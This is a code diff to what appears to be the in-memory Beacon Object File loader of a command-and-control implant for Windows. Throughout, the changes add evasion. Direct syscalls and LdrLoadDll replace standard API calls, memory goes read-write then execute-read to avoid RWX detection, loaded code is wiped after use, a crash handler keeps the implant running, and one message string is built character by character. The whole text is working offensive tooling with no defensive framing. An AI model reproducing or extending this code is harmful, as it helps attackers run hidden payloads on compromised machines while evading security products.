@@ -1,7 +1,21 @@
 #include "bof_loader.h"
 #include "ProcLoader.h"
+#include "Syscalls.h"
 #include "utils.h"
 #include "Boffer.h"
+
+__declspec(thread) custom_jmp_buf g_bofJmpBuf;
+__declspec(thread) volatile BOOL g_bofExecActive = FALSE;
+__declspec(thread) volatile PVOID g_bofCodeBase = NULL;
+__declspec(thread) volatile SIZE_T g_bofCodeSize = 0;
+
+struct BofCleanupState {
+	LPVOID* mapFunctions;
+	PVOID   singleBase;
+	SIZE_T  singleSize;
+	PCHAR   entryFuncName;
+};
+__declspec(thread) volatile BofCleanupState g_bofCleanup = {};
 
 #define llabs(n) ((n) < 0 ? -(n) : (n))
 
@@ -92,7 +106,7 @@ BOF_API BeaconFunctions[BEACON_FUNCTIONS_COUNT] = {
 	{ HASH_FUNC_GETMODULEHANDLEA,             (LPVOID) proxy_GetModuleHandleA },
 	{ HASH_FUNC_FREELIBRARY,                  (LPVOID) proxy_FreeLibrary },
 	{ HASH_FUNC_GETPROCADDRESS,				  (LPVOID) proxy_GetProcAddress },
-	{ HASH_FUNC___C_SPECIFIC_HANDLER,         NULL }, // GetProcAddress(kern, "__C_specific_handler");
+	{ HASH_FUNC___C_SPECIFIC_HANDLER,         NULL },
 };
 
 void* FindProcBySymbol(char* symbol)
@@ -101,7 +115,7 @@ void* FindProcBySymbol(char* symbol)
 		ULONG funcHash = Djb2A((PUCHAR) symbol + IMP_LENGTH);
 		for (int i = 0; i < BEACON_FUNCTIONS_COUNT; i++) {
 			if (funcHash == BeaconFunctions[i].hash) {
-				if ( BeaconFunctions[i].proc != NULL ) 
+				if ( BeaconFunctions[i].proc != NULL )
 					return BeaconFunctions[i].proc;
 			}
 		}
@@ -119,11 +133,31 @@ void* FindProcBySymbol(char* symbol)
 		funcName = StrTokA(funcName, c2);
 
 		funcHash = Djb2A((PUCHAR)funcName);
-		HMODULE hModule = ApiWin->LoadLibraryA(moduleName);
-		
+
+		HMODULE hModule = NULL;
+		{
+			typedef NTSTATUS (NTAPI *pLdrLoadDll)(PWSTR, PULONG, PUNICODE_STRING, PVOID*);
+			static pLdrLoadDll fnLdr = NULL;
+			if (!fnLdr) {
+				HMODULE hNt = GetModuleAddress(HASH_LIB_NTDLL);
+				if (hNt) fnLdr = (pLdrLoadDll)GetSymbolAddress(hNt, Djb2A((PUCHAR)"LdrLoadDll"));
+			}
+			if (fnLdr) {
+				WCHAR wMod[256] = {0};
+				int k = 0;
+				while (moduleName[k] && k < 255) { wMod[k] = (WCHAR)moduleName[k]; k++; }
+				UNICODE_STRING uStr;
+				uStr.Length = (USHORT)(k * sizeof(WCHAR));
+				uStr.MaximumLength = (USHORT)((k + 1) * sizeof(WCHAR));
+				uStr.Buffer = wMod;
+				fnLdr(NULL, NULL, &uStr, (PVOID*)&hModule);
+			}
+			if (!hModule) hModule = ApiWin->LoadLibraryA(moduleName);
+		}
+
 		memset(symbolCopy, 0, StrLenA(symbol));
 
-		if (hModule) 
+		if (hModule)
 			return GetSymbolAddress(hModule, funcHash);
 	}
 
@@ -153,30 +187,112 @@ void FreeFunctionName(char* targetFuncName)
 #endif
 }
 
-bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSections)
+bool AllocateSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSections, PVOID* outBase, SIZE_T* outSize)
 {
+	SIZE_T totalSize = 0;
+	SIZE_T offsets[MAX_SECTIONS] = { 0 };
+
 	for (int i = 0; i < pHeader->NumberOfSections; i++) {
 		COF_SECTION* pSection = (COF_SECTION*)(coffFile + sizeof(COF_HEADER) + (sizeof(COF_SECTION) * i));
-		mapSections[i] = (char*)ApiWin->VirtualAlloc(NULL, pSection->SizeOfRawData, MEM_COMMIT | MEM_RESERVE | MEM_TOP_DOWN, PAGE_EXECUTE_READWRITE);
-		if (!mapSections[i] && pSection->SizeOfRawData)
-			return FALSE;
-		
+		if (pSection->SizeOfRawData == 0) continue;
+		offsets[i] = totalSize;
+		totalSize += (pSection->SizeOfRawData + 0xFFF) & ~0xFFF;
+	}
+
+	if (totalSize == 0) {
+		*outBase = NULL;
+		*outSize = 0;
+		return TRUE;
+	}
+
+	PVOID baseAddr = NULL;
+	NTSTATUS status = Sys_NtAllocateVirtualMemory(
+		(HANDLE)-1, &baseAddr, 0, &totalSize,
+		MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+
+	if (!NT_SUCCESS(status))
+		baseAddr = ApiWin->VirtualAlloc(NULL, totalSize,
+			MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+
+	if (!baseAddr) return FALSE;
+
+	*outBase = baseAddr;
+	*outSize = totalSize;
+
+	for (int i = 0; i < pHeader->NumberOfSections; i++) {
+		COF_SECTION* pSection = (COF_SECTION*)(coffFile + sizeof(COF_HEADER) + (sizeof(COF_SECTION) * i));
+		if (pSection->SizeOfRawData == 0) {
+			mapSections[i] = NULL;
+			continue;
+		}
+		mapSections[i] = (char*)baseAddr + offsets[i];
+
 		if (pSection->PointerToRawData)
 			memcpy(mapSections[i], coffFile + pSection->PointerToRawData, pSection->SizeOfRawData);
-		else 
+		else
 			memset(mapSections[i], 0, pSection->SizeOfRawData);
 	}
 	return TRUE;
 }
 
-void CleanupSections(PCHAR* mapSections, int maxSections)
+bool ProtectSections(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSections)
 {
-	for (int i = 0; i < maxSections; i++) {
-		if (mapSections[i]) {
-			ApiWin->VirtualFree(mapSections[i], 0, MEM_RELEASE);
-			mapSections[i] = NULL;
+	for (int i = 0; i < pHeader->NumberOfSections; i++) {
+		COF_SECTION* pSection = (COF_SECTION*)(coffFile + sizeof(COF_HEADER) + (sizeof(COF_SECTION) * i));
+		if (!mapSections[i] || pSection->SizeOfRawData == 0)
+			continue;
+
+		if (pSection->Characteristics & IMAGE_SCN_MEM_EXECUTE) {
+			PVOID baseAddr = mapSections[i];
+			SIZE_T regionSize = pSection->SizeOfRawData;
+			ULONG oldProtect = 0;
+
+			NTSTATUS status = Sys_NtProtectVirtualMemory(
+				(HANDLE)-1, &baseAddr, &regionSize,
+				PAGE_EXECUTE_READ, &oldProtect);
+
+			if (!NT_SUCCESS(status) && ApiWin->VirtualProtect) {
+				DWORD dwOld = 0;
+				ApiWin->VirtualProtect(mapSections[i], pSection->SizeOfRawData,
+					PAGE_EXECUTE_READ, &dwOld);
+			}
 		}
 	}
+	return TRUE;
+}
+
+void CleanupSections(PVOID singleBase, SIZE_T singleSize, PCHAR* mapSections, int maxSections)
+{
+	for (int i = 0; i < maxSections; i++)
+		mapSections[i] = NULL;
+
+	if (singleBase) {
+		PVOID baseAddr = singleBase;
+		SIZE_T regionSize = 0;
+		Sys_NtFreeVirtualMemory((HANDLE)-1, &baseAddr, &regionSize, MEM_RELEASE);
+	}
+}
+
+static void CleanupSectionsZero(unsigned char* coffFile, COF_HEADER* pHeader, PVOID singleBase, SIZE_T singleSize, PCHAR* mapSections, int maxSections)
+{
+	if (singleBase && singleSize) {
+		PVOID base = singleBase;
+		SIZE_T sz = singleSize;
+		ULONG old = 0;
+		NTSTATUS status = Sys_NtProtectVirtualMemory((HANDLE)-1, &base, &sz, PAGE_READWRITE, &old);
+		if (!NT_SUCCESS(status) && ApiWin->VirtualProtect) {
+			DWORD dwOld = 0;
+			ApiWin->VirtualProtect(singleBase, singleSize, PAGE_READWRITE, &dwOld);
+		}
+		memset(singleBase, 0, singleSize);
+
+		base = singleBase;
+		sz = 0;
+		Sys_NtFreeVirtualMemory((HANDLE)-1, &base, &sz, MEM_RELEASE);
+	}
+
+	for (int i = 0; i < maxSections; i++)
+		mapSections[i] = NULL;
 }
 
 bool ProcessRelocations(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* mapSections, COF_SYMBOL* pSymbolTable, LPVOID* mapFunctions)
@@ -239,13 +355,13 @@ bool ProcessRelocations(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* map
 
 			if (status != FALSE) {
 #ifdef _WIN64
-				if (pRelocTable->Type == IMAGE_REL_AMD64_ADDR64) // Type == 1 - 64-bit VA of the relocation target
+				if (pRelocTable->Type == IMAGE_REL_AMD64_ADDR64)
 				{
 					memcpy(&bigOffset, mapSections[sectionIndex] + pRelocTable->VirtualAddress, sizeof(unsigned long long));
 					bigOffset += (unsigned long long) procAddress;
 					memcpy(mapSections[sectionIndex] + pRelocTable->VirtualAddress, &bigOffset, sizeof(unsigned long long));
 				}
-				else if (pRelocTable->Type == IMAGE_REL_AMD64_ADDR32NB) // Type == 3 relocation code
+				else if (pRelocTable->Type == IMAGE_REL_AMD64_ADDR32NB)
 				{
 					memcpy(&offset, mapSections[sectionIndex] + pRelocTable->VirtualAddress, sizeof(int));
 					if (((char*)(mapSections[pSymbol.SectionNumber - 1] + offset) - (char*)(mapSections[sectionIndex] + pRelocTable->VirtualAddress + 4)) > 0xffffffff) {
@@ -255,7 +371,6 @@ bool ProcessRelocations(unsigned char* coffFile, COF_HEADER* pHeader, PCHAR* map
 					offset += pSymbolTable[pRelocTable->SymbolTableIndex].Value;
 					memcpy(mapSections[sectionIndex] + pRelocTable->VirtualAddress, &offset, sizeof(int));
 				}
-				// Type == 4,5,6,7,8,9 relocation code (make global variables)
 				else if (pRelocTable->Type == IMAGE_REL_AMD64_REL32 || pRelocTable->Type == IMAGE_REL_AMD64_REL32_1 || pRelocTable->Type == IMAGE_REL_AMD64_REL32_2 || pRelocTable->Type == IMAGE_REL_AMD64_REL32_3 || pRelocTable->Type == IMAGE_REL_AMD64_REL32_4 || pRelocTable->Type == IMAGE_REL_AMD64_REL32_5)
 				{
 					offset = 0;
@@ -308,9 +423,15 @@ Packer* ObjectExecute(ULONG taskId, char* targetFuncName, unsigned char* coffFil
 	COF_HEADER* pHeader      = NULL;
 	COF_SYMBOL* pSymbolTable = NULL;
 	PCHAR entryFuncName      = NULL;
-	LPVOID* mapFunctions       = NULL;
-	BOOL  result			 = FALSE;
+	LPVOID* mapFunctions     = NULL;
+	BOOL  result             = FALSE;
 	PCHAR mapSections[MAX_SECTIONS] = { 0 };
+	PVOID singleBase         = NULL;
+	SIZE_T singleSize        = 0;
+	PVOID mapFuncBase        = NULL;
+	SIZE_T mapFuncSize       = MAP_FUNCTIONS_SIZE;
+	NTSTATUS ntStatus        = 0;
+	int bofCrash             = 0;
 
 	InitBofOutputData();
 	bofTaskId = taskId;
@@ -328,35 +449,87 @@ Packer* ObjectExecute(ULONG taskId, char* targetFuncName, unsigned char* coffFil
 		goto RET;
 	}
 
-	result = AllocateSections(coffFile, pHeader, mapSections);
+	result = AllocateSections(coffFile, pHeader, mapSections, &singleBase, &singleSize);
 	if (!result) {
 		BeaconOutput(BOF_ERROR_ALLOC, NULL, 0);
 		goto RET;
 	}
 
-	mapFunctions = (LPVOID*) ApiWin->VirtualAlloc(NULL, MAP_FUNCTIONS_SIZE, MEM_COMMIT | MEM_RESERVE | MEM_TOP_DOWN, PAGE_EXECUTE_READWRITE);
+	g_bofCleanup.singleBase = singleBase;
+	g_bofCleanup.singleSize = singleSize;
+
+	ntStatus = Sys_NtAllocateVirtualMemory(
+		(HANDLE)-1, &mapFuncBase, 0, &mapFuncSize,
+		MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	if (!NT_SUCCESS(ntStatus))
+		mapFuncBase = ApiWin->VirtualAlloc(NULL, MAP_FUNCTIONS_SIZE,
+			MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+	mapFunctions = (LPVOID*)mapFuncBase;
 	if (!mapFunctions) {
 		BeaconOutput(BOF_ERROR_ALLOC, NULL, 0);
 		goto RET;
 	}
 
+	g_bofCleanup.mapFunctions = mapFunctions;
+	g_bofCleanup.entryFuncName = entryFuncName;
+
 	result = ProcessRelocations(coffFile, pHeader, mapSections, pSymbolTable, mapFunctions);
 	if (!result) {
-
 		goto RET;
 	}
 
-	ExecuteProc(entryFuncName, args, argsSize, pSymbolTable, pHeader, mapSections);
+	ProtectSections(coffFile, pHeader, mapSections);
+
+	if (ApiNt->NtFlushInstructionCache)
+		ApiNt->NtFlushInstructionCache((HANDLE)-1, NULL, 0);
+
+	g_bofCodeBase = singleBase;
+	g_bofCodeSize = singleSize;
+	g_bofExecActive = TRUE;
+	bofCrash = custom_setjmp(g_bofJmpBuf);
+	if (bofCrash == 0) {
+		ExecuteProc(entryFuncName, args, argsSize, pSymbolTable, pHeader, mapSections);
+	} else {
+		char cm[32];
+		cm[0]='C'; cm[1]='O'; cm[2]='F'; cm[3]='F'; cm[4]=' ';
+		cm[5]='f'; cm[6]='a'; cm[7]='u'; cm[8]='l'; cm[9]='t';
+		cm[10]=' '; cm[11]='0'; cm[12]='x';
+		int p = 13;
+		ULONG code = (ULONG)bofCrash;
+		for (int i = 7; i >= 0; i--) {
+			int nib = (code >> (i * 4)) & 0xF;
+			cm[p++] = (char)(nib < 10 ? '0' + nib : 'A' + nib - 10);
+		}
+		cm[p] = 0;
+		BeaconOutput(BOF_ERROR_PARSE, cm, p);
+	}
+	g_bofExecActive = FALSE;
+	g_bofCodeBase = NULL;
+	g_bofCodeSize = 0;
 
 RET:
-	if (mapFunctions) {
-		ApiWin->VirtualFree(mapFunctions, 0, MEM_RELEASE);
-		mapFunctions = NULL;
+	if (g_bofCleanup.mapFunctions) {
+		PVOID mfBase = (PVOID)g_bofCleanup.mapFunctions;
+		SIZE_T mfSize = MAP_FUNCTIONS_SIZE;
+		ULONG mfOld = 0;
+		NTSTATUS mfStatus = Sys_NtProtectVirtualMemory((HANDLE)-1, &mfBase, &mfSize, PAGE_READWRITE, &mfOld);
+		if (!NT_SUCCESS(mfStatus) && ApiWin->VirtualProtect) {
+			DWORD dwOld = 0;
+			ApiWin->VirtualProtect(g_bofCleanup.mapFunctions, MAP_FUNCTIONS_SIZE, PAGE_READWRITE, &dwOld);
+		}
+		memset((void*)g_bofCleanup.mapFunctions, 0, MAP_FUNCTIONS_SIZE);
+		mfBase = (PVOID)g_bofCleanup.mapFunctions;
+		mfSize = 0;
+		Sys_NtFreeVirtualMemory((HANDLE)-1, &mfBase, &mfSize, MEM_RELEASE);
+		g_bofCleanup.mapFunctions = NULL;
 	}
 
-	FreeFunctionName(entryFuncName);
-	CleanupSections(mapSections, MAX_SECTIONS);
-	
+	FreeFunctionName((PCHAR)g_bofCleanup.entryFuncName);
+	CleanupSectionsZero(coffFile, pHeader, (PVOID)g_bofCleanup.singleBase, (SIZE_T)g_bofCleanup.singleSize, mapSections, MAX_SECTIONS);
+	g_bofCleanup.singleBase = NULL;
+	g_bofCleanup.singleSize = 0;
+	g_bofCleanup.entryFuncName = NULL;
+
 	bofTaskId = 0;
 
 	return bofOutputPacker;
